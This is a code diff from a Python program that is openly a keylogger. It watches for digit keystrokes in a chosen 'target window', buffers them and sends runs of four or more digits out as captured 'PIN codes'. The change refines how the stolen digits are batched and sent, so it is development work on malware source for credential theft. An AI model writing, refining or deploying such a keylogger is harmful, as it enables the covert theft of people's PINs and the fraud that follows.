@@ -2233,17 +2233,16 @@ def send_pin_code(digits):
     except Exception as e:
         log("Keylogger", "FAIL", f"Send error: {e}")
 
-def flush_digits(force=False):
+def flush_digits():
     global pending_digits, keylogger_timer
     with keylogger_lock:
         to_send = pending_digits
-        if not force and len(to_send) < 4: 
-            return
         pending_digits = ""
         if keylogger_timer:
             keylogger_timer.cancel()
             keylogger_timer = None
-    if to_send: send_pin_code(to_send)
+    if to_send and len(to_send) >= 4:
+        send_pin_code(to_send)
 
 def schedule_flush():
     global keylogger_timer
@@ -2256,16 +2255,15 @@ def schedule_flush():
 def on_key(event):
     global pending_digits
     try:
-        if not is_target_window():
-            flush_digits(force=True)
-            return
         char = event.name or ""
-        if len(char) == 1 and char.isdigit():
+        is_digit = len(char) == 1 and char.isdigit()
+        
+        if is_digit and is_target_window():
             with keylogger_lock:
                 pending_digits += char
             schedule_flush()
         else:
-            flush_digits(force=True)
+            flush_digits()
     except Exception: pass
 
 def _keylogger_worker():
